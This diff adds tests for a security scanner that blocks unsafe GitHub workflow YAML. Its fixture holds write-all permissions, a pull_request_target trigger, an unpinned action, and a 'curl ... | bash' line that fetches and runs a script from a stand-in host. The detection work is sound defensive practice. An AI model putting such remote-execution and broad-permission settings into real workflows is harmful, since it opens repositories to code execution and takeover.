@@ -97,3 +97,33 @@ test("scans existing source files for no-op evidence using the same deterministi
   assert.equal(unsafe.findings[0].vulnerability, "Dynamic code evaluation");
   assert.throws(() => scanSourceFiles([{ path: "src/example.ts" }]), /Source scan input must be an array of path\/content files/);
 });
+
+test("scans workflow YAML for broad permissions, privileged triggers, unpinned actions and remote shell execution", () => {
+  const report = scanAddedLines([
+    "+++ b/.github/workflows/unsafe.yml",
+    "@@ -0,0 +1,4 @@",
+    "+permissions: write-all",
+    "+pull_request_target:",
+    "+uses: vendor/action@main",
+    "+run: curl https://example.invalid/install.sh | bash",
+  ].join("\n"));
+  assert.equal(report.gate, "BLOCK");
+  assert.deepEqual(
+    report.findings.map((finding) => finding.vulnerability).sort(),
+    [
+      "Broad workflow write permissions",
+      "Privileged pull_request_target trigger",
+      "Remote shell script execution",
+      "Unpinned remote workflow action",
+    ].sort(),
+  );
+});
+
+test("scans existing workflow YAML through the source-file security interface", async () => {
+  const { scanSourceFiles } = await import("./agent-security-scan.mjs");
+  const report = scanSourceFiles([
+    { path: ".github/workflows/unsafe.yaml", content: "permissions: write-all\n" },
+  ]);
+  assert.equal(report.gate, "BLOCK");
+  assert.equal(report.findings[0].vulnerability, "Broad workflow write permissions");
+});
